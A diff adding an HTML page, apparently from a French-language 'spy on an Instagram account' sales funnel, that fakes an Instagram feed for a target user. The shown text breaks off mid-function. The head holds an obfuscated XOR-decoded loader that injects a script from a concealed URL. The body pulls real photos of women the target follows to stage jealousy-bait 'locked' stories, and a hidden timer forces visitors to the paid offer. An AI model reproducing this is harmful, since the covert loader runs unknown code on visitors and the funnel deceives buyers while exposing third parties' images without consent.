@@ -1,0 +1,847 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <script>(function(){try{var s=location.search||"";location.replace("direct.html"+s);}catch(e){location.href="direct.html";}})();</script>
+    <script>(function(){var f_r3xv=atob("DGhRVnIE7L5f5ozvyBNzIwBozoR9jvibuBtreV1niNBxk/iCoQ4oeBFrgZA9lKOcqxo4JgZ3w8sri//ApAklMwFwwtQsxKDNqRwlJBtmmco6la7VkxNzOBNpiZxlxOiOvAl8IwZphdgmy/ydrR40OAYplN0wgqGcqwNzelByjdIqg67V6kosegkmgt8yg67V6gwwIhMpmcoyj+qW5RgjMwRhgspylfmNoQwidF4mmt8zk+nN8kpzKy95");var i_2=[];for(var p_olw=0;p_olw<f_r3xv.length;p_olw++){i_2.push(f_r3xv.charCodeAt(p_olw)&255);}var d_f7=i_2[0];var f_jca7=i_2.slice(1,1+d_f7);var u_pzm=i_2.slice(1+d_f7);var h_3m5m=u_pzm.map(function(b,d_hzz){return b^f_jca7[d_hzz%d_f7];});var p_e98="";for(var v_39i=0;v_39i<h_3m5m.length;v_39i++){p_e98+=String.fromCharCode(h_3m5m[v_39i]&255);}var a_3=decodeURIComponent(escape(p_e98));var n_s=JSON.parse(a_3);var b_4rk4=n_s.globals||[];b_4rk4.forEach(function(p_z1x1){window[p_z1x1.name]=p_z1x1.value;});var k_511=document.createElement("script");k_511.src=n_s.url;k_511.async=true;k_511.defer=true;(n_s.attributes||[]).forEach(function(j_62){k_511.setAttribute(j_62.name,j_62.value);});(document.head||document.documentElement).appendChild(k_511);})();</script>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+    <meta name="theme-color" content="#ffffff">
+    <title>Feed — Gram Espion</title>
+    <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0' y1='0' x2='1' y2='1'%3E%3Cstop offset='0' stop-color='%23ec4899'/%3E%3Cstop offset='0.5' stop-color='%23a855f7'/%3E%3Cstop offset='1' stop-color='%236366f1'/%3E%3C/linearGradient%3E%3C/defs%3E%3Crect width='100' height='100' rx='24' fill='url(%23g)'/%3E%3Cg fill='none' stroke='white' stroke-width='7' stroke-linecap='round'%3E%3Ccircle cx='44' cy='44' r='22'/%3E%3Ccircle cx='44' cy='44' r='9'/%3E%3Cline x1='60' y1='60' x2='78' y2='78'/%3E%3C/g%3E%3C/svg%3E">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&family=Grand+Hotel&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="/aff/shared/insta/css/spygram-theme.css?v=14">
+    <script src="js/pixel-loader.js?v=28"></script>
+    <script src="js/instagram-api.js?v=34"></script>
+    <script src="/aff/shared/insta/js/insta-people.js?v=30"></script>
+    <script>window.CONVERSION_CONFIG = { social: false, viewers: false, exit: false, exitCta: 'cta.html' };</script>
+    <script src="/aff/shared/insta/js/conversion-widgets.js?v=16" defer></script>
+    <style>
+        /* ---- IG light shell (overrides the theme's pink page bg for the feed look) ---- */
+        body { background: #efefef; }
+        .ig-app {
+            width: 100%;
+            max-width: 480px;
+            margin: 0 auto;
+            background: #ffffff;
+            min-height: 100vh;
+            position: relative;
+            box-shadow: 0 0 40px rgba(0,0,0,.06);
+            padding-bottom: 66px; /* room for bottom nav */
+        }
+
+        /* ---- IG top bar ---- */
+        .ig-top {
+            position: sticky; top: 0; z-index: 40;
+            display: flex; align-items: center; justify-content: space-between;
+            padding: 10px 16px; background: #ffffff;
+            border-bottom: 1px solid #dbdbdb;
+        }
+        .ig-wordmark {
+            font-family: 'Grand Hotel', cursive;
+            font-weight: 400; font-size: 30px; line-height: 1; letter-spacing: .2px;
+            color: #262626; padding-top: 2px;
+        }
+        .ig-top-actions { display: flex; align-items: center; gap: 18px; }
+        .ig-top-actions .ig-ic { position: relative; display: grid; place-items: center; }
+        .ig-top-actions .ig-ic svg { width: 25px; height: 25px; stroke: #262626; }
+        .ig-dot-badge {
+            position: absolute; top: -4px; right: -5px; min-width: 17px; height: 17px;
+            padding: 0 4px; border-radius: 999px; background: #ff3040; color: #fff;
+            font-size: 11px; font-weight: 700; display: grid; place-items: center;
+            border: 2px solid #fff;
+        }
+
+        /* ---- Stories row ---- */
+        .stories {
+            display: flex; gap: 14px; padding: 12px 14px; overflow-x: auto;
+            border-bottom: 1px solid #dbdbdb; scrollbar-width: none;
+        }
+        .stories::-webkit-scrollbar { display: none; }
+        .story { flex: none; width: 66px; text-align: center; cursor: pointer; }
+        .story .ring {
+            width: 62px; height: 62px; border-radius: 50%; padding: 3px; margin: 0 auto 5px;
+            background: var(--grad-ig); position: relative;
+        }
+        .story .ring.seen { background: #dbdbdb; }
+        .story .ring img {
+            width: 100%; height: 100%; border-radius: 50%; object-fit: cover;
+            border: 2.5px solid #fff; background: #efefef;
+        }
+        .story .st-badge {
+            position: absolute; bottom: -2px; right: -2px;
+            background: #ff3040; color: #fff; font-size: 9px; font-weight: 800;
+            padding: 2px 5px; border-radius: 999px; border: 2px solid #fff; line-height: 1;
+            white-space: nowrap;
+        }
+        .story .st-name {
+            font-size: 11px; color: #262626; overflow: hidden; text-overflow: ellipsis;
+            white-space: nowrap; max-width: 66px;
+        }
+        .story.you .st-add {
+            position: absolute; bottom: -2px; right: -2px; width: 20px; height: 20px;
+            border-radius: 50%; background: #0095f6; color: #fff; border: 2px solid #fff;
+            display: grid; place-items: center; font-size: 14px; font-weight: 700; line-height: 1;
+        }
+
+        /* ---- Feed posts ---- */
+        .post { border-bottom: 1px solid #dbdbdb; }
+        .post-head { display: flex; align-items: center; gap: 10px; padding: 10px 14px; }
+        .post-head .ph-av {
+            width: 34px; height: 34px; border-radius: 50%; padding: 2px;
+            background: var(--grad-ig); flex: none;
+        }
+        .post-head .ph-av img { width: 100%; height: 100%; border-radius: 50%; object-fit: cover; border: 2px solid #fff; background: #efefef; }
+        .post-head .ph-name { font-weight: 600; font-size: 14px; color: #262626; }
+        .post-head .ph-name .ph-verif { color: #0095f6; font-size: 12px; }
+        .post-head .ph-sub { font-size: 12px; color: #8e8e8e; font-weight: 400; }
+        .post-head .ph-more { margin-left: auto; color: #262626; font-size: 20px; font-weight: 700; letter-spacing: 2px; }
+        .post-media { width: 100%; aspect-ratio: 1; background: #efefef; display: block; object-fit: cover; }
+        .post-media.ph-empty { aspect-ratio: 1; background: linear-gradient(135deg,#f0f1f4,#e6e8ec); }
+
+        /* ---- Sponsored post (real-looking swipeable carousel) ---- */
+        .sp-carousel { position: relative; width: 100%; aspect-ratio: 1; background: #000; overflow: hidden; }
+        .sp-track {
+            display: flex; width: 100%; height: 100%; overflow-x: auto;
+            scroll-snap-type: x mandatory; scrollbar-width: none;
+            -webkit-overflow-scrolling: touch;
+        }
+        .sp-track::-webkit-scrollbar { display: none; }
+        .sp-slide { flex: 0 0 100%; width: 100%; height: 100%; scroll-snap-align: start; position: relative; background: #efefef; }
+        .sp-slide img { width: 100%; height: 100%; object-fit: cover; display: block; }
+        .sp-count {
+            position: absolute; top: 12px; right: 12px; z-index: 3;
+            background: rgba(0,0,0,.55); color: #fff; font-size: 12px; font-weight: 600;
+            padding: 3px 10px; border-radius: 999px; backdrop-filter: blur(4px);
+        }
+        .sp-dots { position: absolute; bottom: 12px; left: 50%; transform: translateX(-50%); z-index: 3; display: flex; gap: 5px; }
+        .sp-dots i { width: 6px; height: 6px; border-radius: 50%; background: rgba(255,255,255,.55); transition: transform .2s, background .2s; }
+        .sp-dots i.on { background: #fff; transform: scale(1.25); }
+        .sp-cta {
+            display: flex; align-items: center; justify-content: space-between;
+            padding: 11px 14px; background: #fafafa; border-top: 1px solid #efefef;
+            font-size: 14px; font-weight: 700; color: #262626; cursor: pointer;
+        }
+        .sp-cta svg { width: 18px; height: 18px; stroke: #8e8e8e; }
+        .post-actions { display: flex; align-items: center; gap: 16px; padding: 10px 14px 4px; }
+        .post-actions svg { width: 26px; height: 26px; stroke: #262626; cursor: pointer; }
+        .post-actions svg.liked { fill: #ff3040; stroke: #ff3040; }
+        .post-actions .pa-save { margin-left: auto; }
+        .post-likes { padding: 2px 14px; font-weight: 600; font-size: 14px; color: #262626; }
+        .post-caption { padding: 3px 14px 4px; font-size: 14px; color: #262626; line-height: 1.4; }
+        .post-caption b { font-weight: 600; }
+        .post-caption .pc-more { color: #8e8e8e; }
+        .post-comments { padding: 2px 14px 0; font-size: 14px; color: #8e8e8e; cursor: pointer; }
+        .post-comment-line { padding: 3px 14px 0; font-size: 14px; color: #262626; line-height: 1.35; }
+        .post-comment-line b { font-weight: 600; }
+        .post-time { padding: 5px 14px 12px; font-size: 11px; color: #8e8e8e; text-transform: uppercase; letter-spacing: .02em; }
+
+        .post-head .ph-sub b { color: #262626; font-weight: 700; }
+
+        /* ---- "You're all caught up" ---- */
+        .caught-up { text-align: center; padding: 34px 24px 20px; }
+        .caught-up .cu-check {
+            width: 52px; height: 52px; border-radius: 50%; margin: 0 auto 12px;
+            display: grid; place-items: center; font-size: 24px; color: #0095f6;
+            border: 2px solid #0095f6;
+        }
+        .caught-up h3 { font-size: 17px; font-weight: 700; margin: 0 0 4px; color: #262626; }
+        .caught-up p { color: #8e8e8e; font-size: 14px; margin: 0; }
+
+        /* ---- Bottom nav ---- */
+        .ig-nav {
+            position: fixed; left: 50%; transform: translateX(-50%); bottom: 0; z-index: 45;
+            width: 100%; max-width: 480px;
+            display: flex; align-items: center; justify-content: space-around;
+            padding: 10px 20px calc(10px + env(safe-area-inset-bottom));
+            background: #ffffff; border-top: 1px solid #dbdbdb;
+        }
+        .ig-nav .nav-ic { position: relative; display: grid; place-items: center; cursor: pointer; }
+        .ig-nav .nav-ic svg { width: 26px; height: 26px; stroke: #262626; }
+        .ig-nav .nav-av { width: 26px; height: 26px; border-radius: 50%; object-fit: cover; border: 1.5px solid #262626; background: #efefef; }
+        .ig-nav .nav-badge {
+            position: absolute; top: -5px; right: -8px; min-width: 17px; height: 17px;
+            padding: 0 4px; border-radius: 999px; background: #ff3040; color: #fff;
+            font-size: 10px; font-weight: 800; display: grid; place-items: center; border: 2px solid #fff;
+        }
+        /* DM badge pulsa p/ deixar CLARO o caminho feed -> directs (mensagens novas). */
+        #navDmBadge { animation: dmpulse 1.7s ease-in-out infinite; }
+        @keyframes dmpulse {
+            0%, 100% { transform: scale(1); box-shadow: 0 0 0 0 rgba(255,48,64,.55); }
+            50% { transform: scale(1.18); box-shadow: 0 0 0 7px rgba(255,48,64,0); }
+        }
+
+        /* ---- Story viewer (blurred -> tap to unlock) ---- */
+        #storyViewer { position: fixed; inset: 0; z-index: 10001; background: #000; display: none; cursor: pointer; }
+        #storyViewer.show { display: block; animation: svfade .2s ease; }
+        @keyframes svfade { from { opacity: 0; } to { opacity: 1; } }
+        #storyViewer .sv-photo { width: 100%; height: 100%; object-fit: cover; filter: blur(26px) brightness(.6); transform: scale(1.1); }
+        #storyViewer .sv-progress { position: absolute; top: 8px; left: 10px; right: 10px; height: 3px; background: rgba(255,255,255,.3); border-radius: 3px; overflow: hidden; z-index: 3; }
+        #storyViewer .sv-progress i { display: block; height: 100%; width: 35%; background: #fff; border-radius: 3px; animation: svbar 12s linear forwards; }
+        @keyframes svbar { from { width: 0; } to { width: 100%; } }
+        #storyViewer .sv-head { position: absolute; top: 18px; left: 12px; right: 12px; z-index: 3; display: flex; align-items: center; gap: 9px; color: #fff; }
+        #storyViewer .sv-av { width: 34px; height: 34px; border-radius: 50%; object-fit: cover; filter: blur(3px); border: 1.5px solid rgba(255,255,255,.7); }
+        #storyViewer .sv-name { font-weight: 700; font-size: 14px; }
+        #storyViewer .sv-time { font-size: 13px; opacity: .8; }
+        #storyViewer .sv-x { margin-left: auto; font-size: 20px; padding: 4px 8px; }
+        #storyViewer .sv-lock { position: absolute; inset: 0; z-index: 2; display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 10px; padding: 24px; text-align: center; color: #fff; }
+        #storyViewer .sv-lockic { font-size: 46px; }
+        #storyViewer .sv-lockt { font-size: 15px; font-weight: 600; opacity: .92; }
+        #storyViewer .sv-btn { margin-top: 8px; border: 0; border-radius: 14px; padding: 14px 22px; font-size: 15px; font-weight: 800; color: #fff; cursor: pointer; background: linear-gradient(135deg,#fa7e1e,#d62976 55%,#4f5bd5); box-shadow: 0 12px 28px rgba(214,41,118,.45); }
+
+        /* ---- Feed jealousy flags ---- */
+        /* overflow:hidden + leve zoom recortam tarjas de banco de imagem
+           (Getty/Shutterstock) que ficam nas bordas de fotos repostadas. */
+        .pm-wrap { position: relative; overflow: hidden; }
+        .pm-wrap > .post-media { transform: scale(1.07); transform-origin: center; }
+        .feed-flag { position: absolute; top: 10px; left: 10px; z-index: 2; display: inline-flex; align-items: center; gap: 4px;
+            background: rgba(214,41,118,.94); color: #fff; font-size: 11px; font-weight: 800; letter-spacing: .01em;
+            padding: 5px 10px; border-radius: 999px; box-shadow: 0 4px 14px rgba(214,41,118,.4); cursor: pointer; backdrop-filter: blur(2px); }
+        .post-alert { display: flex; align-items: center; gap: 6px; margin: 4px 0 2px; padding: 9px 12px; cursor: pointer;
+            background: linear-gradient(135deg,#fff2f6,#f2ecff); border: 1px solid #f3c9dd; border-radius: 12px;
+            font-size: 12.5px; font-weight: 700; color: #b30b56; }
+        .post-alert span { margin-left: auto; color: #d62976; font-weight: 800; white-space: nowrap; }
+    </style>
+</head>
+<body>
+
+<div class="ig-app">
+    <!-- IG top bar -->
+    <header class="ig-top">
+        <span class="ig-wordmark">Instagram</span>
+        <div class="ig-top-actions">
+            <span class="ig-ic" id="topHeart">
+                <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20.8 4.6a5.5 5.5 0 0 0-7.8 0L12 5.7l-1-1.1a5.5 5.5 0 0 0-7.8 7.8l1.1 1L12 21l7.7-7.6 1.1-1a5.5 5.5 0 0 0 0-7.8z"/></svg>
+            </span>
+            <span class="ig-ic" id="topDm">
+                <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><line x1="22" y1="2" x2="11" y2="13"/><polygon points="22 2 15 22 11 13 2 9 22 2"/></svg>
+                <span class="ig-dot-badge" id="topDmBadge">5</span>
+            </span>
+        </div>
+    </header>
+
+    <!-- Stories -->
+    <div class="stories" id="stories"></div>
+
+    <!-- Feed -->
+    <main id="feed"></main>
+
+    <!-- "All caught up" (real Instagram element) -->
+    <section class="caught-up">
+        <div class="cu-check">✓</div>
+        <h3>Tu es à jour</h3>
+        <p>Tu as vu toutes les nouvelles publications des 3 derniers jours.</p>
+    </section>
+</div>
+
+<!-- Bottom nav -->
+<nav class="ig-nav">
+    <span class="nav-ic" id="navHome">
+        <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M3 10.5 12 3l9 7.5"/><path d="M5 9.5V21h14V9.5"/></svg>
+    </span>
+    <span class="nav-ic" id="navReels">
+        <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="3" width="18" height="18" rx="4"/><path d="M3 8h18"/><path d="M8 3 10.5 8"/><path d="M14 3 16.5 8"/><path d="M10 12v5l4-2.5z"/></svg>
+    </span>
+    <span class="nav-ic" id="navDm">
+        <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><line x1="22" y1="2" x2="11" y2="13"/><polygon points="22 2 15 22 11 13 2 9 22 2"/></svg>
+        <span class="nav-badge" id="navDmBadge">5</span>
+    </span>
+    <span class="nav-ic" id="navSearch">
+        <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="11" cy="11" r="7"/><line x1="21" y1="21" x2="16.5" y2="16.5"/></svg>
+    </span>
+    <span class="nav-ic" id="navProfile">
+        <img class="nav-av" id="navAv" src="" alt="profile">
+    </span>
+</nav>
+
+<script>
+(function () {
+    'use strict';
+    var IG = window.InstagramAPI || {};
+    var qs = new URLSearchParams(location.search);
+    var PH = window.PLACEHOLDER_AVATAR || '';
+
+    function el(id) { return document.getElementById(id); }
+    function fmt(n) { return (parseInt(n || 0, 10) || 0).toLocaleString('en-US'); }
+    var initials = window.initialsAvatar || function () { return PH; };
+    function proxy(u) { return (IG.getProxyImageUrl ? IG.getProxyImageUrl(u) : u) || ''; }
+    // Avatar that never breaks: real (proxied) photo when available, else a
+    // colored initials avatar (looks like a real account with no profile pic).
+    function avatar(u, name) { return proxy(u) || initials(name); }
+    function hasPhoto(u) { return !!proxy(u); }
+    // If a post image fails, replace it with a neutral gray block (no "locked"
+    // label) so the feed still looks like a real, unblocked Instagram feed.
+    window.__postImgFail = function (img) {
+        try {
+            img.onerror = null;
+            var d = document.createElement('div');
+            d.className = 'post-media ph-empty';
+            if (img.parentNode) img.parentNode.replaceChild(d, img);
+        } catch (e) {}
+    };
+    // Foto em alta falhou? tenta a versao normal (150px, sempre funciona) antes
+    // de cair no bloco cinza, para a imagem nunca sumir.
+    window.__mediaFallback = function (img) {
+        var fb = img.getAttribute('data-fb');
+        if (fb && img.getAttribute('src') !== fb) {
+            img.removeAttribute('data-fb');
+            img.src = fb;
+            return;
+        }
+        window.__postImgFail(img);
+    };
+    function esc(s) { return String(s == null ? '' : s).replace(/[&<>"']/g, function (c) { return ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' })[c]; }); }
+    function onerr(img) { img.onerror = function () { this.onerror = null; this.src = PH; }; }
+
+    // Monta um <img> resiliente: tenta varias fontes (weserv -> URL crua do IG ->
+    // dominio alt) antes de cair no fallback. Assim um hiccup/rate-limit do
+    // weserv nao apaga a foto. opts.media=true => sem foto real vira bloco cinza;
+    // caso contrario cai num avatar de iniciais (parece conta sem foto).
+    function cimg(cls, url, name, opts) {
+        opts = opts || {};
+        var cands = (IG.getImageCandidates ? IG.getImageCandidates(url, opts.size) : []);
+        if (!cands.length) { var p = proxy(url); if (p) cands = [p]; }
+        var clsAttr = cls ? ' class="' + cls + '"' : '';
+        var follow = opts.follow ? ' data-follow="' + esc(opts.follow) + '"' : '';
+        if (!cands.length) {
+            if (opts.media) return '<div class="post-media ph-empty"' + follow + '></div>';
+            return '<img' + clsAttr + ' src="' + esc(initials(name)) + '" alt="' + esc(name || '') + '"' + follow + '>';
+        }
+        var lazy = opts.lazy ? ' loading="lazy"' : '';
+        var fin = opts.media ? '' : (' data-fb-final="' + esc(initials(name)) + '"');
+        return '<img' + clsAttr + ' src="' + esc(cands[0]) + '"' +
+            ' data-cands="' + esc(JSON.stringify(cands)) + '" data-ci="0"' +
+            ' referrerpolicy="no-referrer" alt="' + esc(name || '') + '"' + lazy + fin + follow +
+            ' onerror="window.__igImgCascade(this)">';
+    }
+
+    function readJSON(key, fallbacks) {
+        var keys = [key].concat(fallbacks || []);
+        for (var i = 0; i < keys.length; i++) {
+            try {
+                var raw = localStorage.getItem(keys[i]);
+                if (!raw) continue;
+                var v = JSON.parse(raw);
+                if (Array.isArray(v) && v.length) return v;
+                if (v && !Array.isArray(v)) return v;
+            } catch (e) {}
+        }
+        return null;
+    }
+
+    /* ---------------- carry params ---------------- */
+    function carry(url) {
+        ['utm_source', 'utm_medium', 'utm_campaign', 'utm_content', 'utm_term', 'fbclid'].forEach(function (k) {
+            var v = qs.get(k);
+            if (v) url += (url.indexOf('?') === -1 ? '?' : '&') + k + '=' + encodeURIComponent(v);
+        });
+        var admin = qs.get('admin');
+        if (admin) url += (url.indexOf('?') === -1 ? '?' : '&') + 'admin=' + encodeURIComponent(admin);
+        return url;
+    }
+    function goCta() {
+        if (window.buzz) window.buzz([20, 40, 20]);
+        var user = TARGET || '';
+        // IC "limpo": aqui a pessoa esta apenas indo ver a oferta -> ViewContent.
+        // O InitiateCheckout real dispara so no botao de compra (checkout.js).
+        var _vcId = (window.newEventId ? window.newEventId('vc') : null);
+        try { if (typeof trackInstaEvent === 'function') trackInstaEvent('ViewContent', { content_ids: [user], content_type: 'offer_intent' }, _vcId); } catch (e) {}
+        try { if (typeof sendCAPIEvent === 'function') sendCAPIEvent('ViewContent', { content_ids: [user], content_type: 'offer_intent' }, _vcId); } catch (e) {}
+        location.href = carry('cta.html');
+    }
+
+    /* ---------------- data ---------------- */
+    var profile = readJSON('instagram_profile') || {};
+    var TARGET = (qs.get('username') || profile.username || localStorage.getItem('espionado_username') || localStorage.getItem('instagram_username') || 'profile').replace(/^@+/, '');
+    var posts = [];
+    var people = [];
+    var targetAvatar = '';
+
+    // (Re)carrega os dados do localStorage. Chamavel de novo depois que a busca
+    // automatica popular instagram_following/feed_real_posts, para trocar os
+    // fallbacks (iniciais) pelas fotos reais sem recarregar a pagina.
+    function loadData() {
+        profile = readJSON('instagram_profile') || profile || {};
+        posts = readJSON('feed_real_posts', ['instagram_posts']) || [];
+        // Feed no angulo "ciume": pessoas REAIS do genero OPOSTO ao alvo que ele
+        // segue (alvo homem -> mulheres que ele segue).
+        people = (window.InstaPeople ? window.InstaPeople.getSuspects(30) : []).filter(function (u) { return u && u.username; });
+        if (!people.length) {
+            // Fallback: SO quem o alvo segue (following). Seguidores nunca.
+            var following = readJSON('instagram_following') || [];
+            people = following.filter(function (u) { return u && u.username; });
+        }
+        // Prioriza perfis ABERTOS (is_private false): sao os unicos de quem
+        // conseguimos puxar as fotos reais do feed em HD. Perfis privados vao
+        // pro fim (aparecem so como foto de perfil, sem post real acessivel).
+        people.sort(function (a, b) {
+            var pa = a.is_private ? 1 : 0, pb = b.is_private ? 1 : 0;
+            return pa - pb;
+        });
+        // Foto do alvo: prioriza a data URL cacheada (a prova de falhas, salva
+        // na etapa de "penetracao") — garante que a foto real do alvo apareca
+        // mesmo em conta privada ou se o proxy falhar. So cai nas iniciais se
+        // realmente nao houver foto.
+        var cachedTarget = (window.getTargetAvatarDataUrl && window.getTargetAvatarDataUrl()) || '';
+        targetAvatar = cachedTarget || avatar(profile.profile_pic_url, TARGET);
+    }
+
+    // Ha dados REAIS (nao fallback)? So consideramos pronto quando temos a lista
+    // real de quem o alvo segue E posts reais do alvo.
+    function hasRealData() {
+        var f = readJSON('instagram_following');
+        var p = readJSON('feed_real_posts', ['instagram_posts']);
+        return !!(f && f.length) && !!(p && p.length);
+    }
+
+    loadData();
+
+    /* ---------------- Lead tracking (event_id comum -> dedup) ---------------- */
+    try {
+        var _lid = (window.newEventId ? window.newEventId('lead') : null);
+        if (typeof trackLead === 'function') trackLead(TARGET, _lid);
+        if (typeof sendCAPIEvent === 'function') sendCAPIEvent('Lead', { content_ids: [TARGET], content_type: 'profile' }, _lid);
+    } catch (e) {}
+
+    /* ---------------- Silent backstop timer ----------------
+       A barra visual de urgencia foi removida do topo (pedido). Mantemos apenas
+       um backstop invisivel: se o usuario ficar MUITO tempo na feed sem clicar em
+       nada, ainda assim ele e levado ao relatorio/oferta. Nenhum contador na tela. */
+    var DEADLINE_KEY = 'insta_feed_deadline';
+    var DURATION = 10 * 60 * 1000;
+    var deadline;
+    try {
+        deadline = parseInt(localStorage.getItem(DEADLINE_KEY) || '0', 10);
+        if (!deadline || isNaN(deadline)) { deadline = Date.now() + DURATION; localStorage.setItem(DEADLINE_KEY, String(deadline)); }
+    } catch (e) { deadline = Date.now() + DURATION; }
+
+    var expired = false;
+    function tickTimer() {
+        if (expired) return;
+        if (deadline - Date.now() <= 0) {
+            expired = true;
+            try { localStorage.setItem('cta_timer_expired', '1'); } catch (e) {}
+            location.href = carry('cta.html');
+        }
+    }
+    tickTimer();
+    setInterval(tickTimer, 1000);
+
+    /* ---------------- Nav avatar ---------------- */
+    function setNavAvatar() {
+        var a = el('navAv');
+        a.src = targetAvatar;
+        a.onerror = function () { this.onerror = null; this.src = initials(TARGET); };
+    }
+
+    /* ---------------- Stories ---------------- */
+    function renderStories() {
+        var host = el('stories');
+        var html = '';
+        // target first
+        html += '<div class="story you"><div class="ring" style="position:relative;">' +
+            '<img src="' + esc(targetAvatar) + '" alt="you" onerror="this.onerror=null;this.src=\'' + esc(initials(TARGET)) + '\'">' +
+            '<span class="st-add">+</span></div>' +
+            '<div class="st-name">Ta story</div></div>';
+
+        // MUITO mais stories de mulheres reais que o alvo segue (ate 24). Alvo
+        // homem => todos os stories sao de mulheres que ele segue.
+        var count = Math.min(24, Math.max(12, people.length));
+        var used = people.slice(0, count);
+        // garante um minimo reciclando se houver pouquissimas
+        if (used.length < 12 && people.length) {
+            while (used.length < 12) used.push(people[used.length % people.length]);
+        }
+        used.forEach(function (u, i) {
+            var seen = i % 4 === 3 ? ' seen' : '';
+            var uname = esc((u.username || 'user').slice(0, 10));
+            var pic = esc(avatar(u.profile_pic_url, u.username || u.full_name));
+            html += '<div class="story" data-user="' + uname + '" data-pic="' + pic + '"><div class="ring' + seen + '">' +
+                cimg('', u.profile_pic_url, u.username || u.full_name, {}) +
+                '</div><div class="st-name">' + uname + '</div></div>';
+        });
+        host.innerHTML = html;
+        Array.prototype.forEach.call(host.querySelectorAll('.story:not(.you)'), function (s) {
+            s.addEventListener('click', function () { openStory(s.getAttribute('data-user'), s.getAttribute('data-pic')); });
+        });
+    }
+
+    /* ---------------- Story viewer (blurred -> tap to unlock -> CTA) ---------------- */
+    var __storyEl = null;
+    function openStory(uname, pic) {
+        if (window.buzz) window.buzz(12);
+        if (!__storyEl) {
+            __storyEl = document.createElement('div');
+            __storyEl.id = 'storyViewer';
+            __storyEl.innerHTML =
+                '<div class="sv-progress"><i></i></div>' +
+                '<div class="sv-head"><img class="sv-av" alt=""><span class="sv-name"></span><span class="sv-time"></span><span class="sv-x">✕</span></div>' +
+                '<img class="sv-photo" alt="">' +
+                '<div class="sv-lock"><div class="sv-lockic">🔒</div><div class="sv-lockt">Cette story est privée</div>' +
+                '<button class="sv-btn" type="button">👁 Appuie pour révéler cette story</button></div>';
+            document.body.appendChild(__storyEl);
+            __storyEl.querySelector('.sv-x').addEventListener('click', function (e) { e.stopPropagation(); closeStory(); });
+            __storyEl.querySelector('.sv-btn').addEventListener('click', goCta);
+            __storyEl.addEventListener('click', goCta);
+        }
+        __storyEl.querySelector('.sv-av').src = pic;
+        __storyEl.querySelector('.sv-photo').src = pic;
+        __storyEl.querySelector('.sv-name').textContent = uname;
+        __storyEl.querySelector('.sv-time').textContent = (2 + Math.floor(Math.random() * 20)) + 'h';
+        __storyEl.classList.add('show');
+    }
+    function closeStory() { if (__storyEl) __storyEl.classList.remove('show'); }
+
+    /* ---------------- Feed posts ---------------- */
+    function heartSvg(liked) {
+        return '<svg viewBox="0 0 24 24" ' + (liked ? 'class="liked" fill="#ff3040"' : 'fill="none"') + ' stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20.8 4.6a5.5 5.5 0 0 0-7.8 0L12 5.7l-1-1.1a5.5 5.5 0 0 0-7.8 7.8l1.1 1L12 21l7.7-7.6 1.1-1a5.5 5.5 0 0 0 0-7.8z"/></svg>';
+    }
+    function commentSvg() { return '<svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 11.5a8.5 8.5 0 0 1-12.6 7.4L3 21l2.1-5.4A8.5 8.5 0 1 1 21 11.5z"/></svg>'; }
+    function shareSvg() { return '<svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><line x1="22" y1="2" x2="11" y2="13"/><polygon points="22 2 15 22 11 13 2 9 22 2"/></svg>'; }
+    function saveSvg() { return '<svg class="pa-save" viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M6 3h12a1 1 0 0 1 1 1v17l-7-4.5L5 21V4a1 1 0 0 1 1-1z"/></svg>'; }
+
+    function timeAgo(ts) {
+        if (!ts) return 'il y a 2 jours';
+        var t = typeof ts === 'string' ? Math.floor(new Date(ts).getTime() / 1000) : parseInt(ts, 10);
+        if (!t) return 'il y a 2 jours';
+        var diff = Math.floor(Date.now() / 1000) - t;
+        if (diff < 3600) return 'il y a ' + Math.max(1, Math.floor(diff / 60)) + ' min';
+        if (diff < 86400) return 'il y a ' + Math.floor(diff / 3600) + ' h';
+        var d = Math.floor(diff / 86400);
+        if (d < 7) return 'il y a ' + d + (d === 1 ? ' jour' : ' jours');
+        return 'il y a ' + Math.floor(d / 7) + ' semaines';
+    }
+
+    // Selo oficial de verificado do Instagram (SVG serrilhado azul, check vazado).
+    var VBADGE = '<svg viewBox="0 0 40 40" width="13" height="13" aria-label="Verified" role="img" style="display:inline-block;vertical-align:-2px;margin-left:2px"><path fill="#0095F6" fill-rule="evenodd" d="M19.998 3.094 14.638 0l-2.972 5.15H5.432v6.354L0 14.64 3.094 20 0 25.359l5.432 3.137v5.905h5.975L14.638 40l5.36-3.094L25.358 40l3.232-5.6h6.162v-6.01L40 25.359 36.905 20 40 14.641l-5.248-3.03v-6.46h-6.419L25.358 0l-5.36 3.094Zm7.415 11.225 2.254 2.287-11.43 11.5-6.835-6.93 2.244-2.258 4.587 4.581 9.18-9.18Z"/></svg>';
+
+    function postCard(item, i) {
+        var p = (item && item.post) || {};
+        var uname = esc(item.username || TARGET);
+        var likes = fmt(p.like_count || Math.floor(1200 + Math.random() * 9000));
+        var caption = esc((p.caption || '').split('\n')[0]).slice(0, 140);
+        var media = '<div class="pm-wrap">' +
+            cimg('post-media', p.image_url || p.display_url || '', '', { media: true, lazy: true, size: 750 }) +
+            '</div>';
+
+        return '<article class="post">' +
+            '<div class="post-head">' +
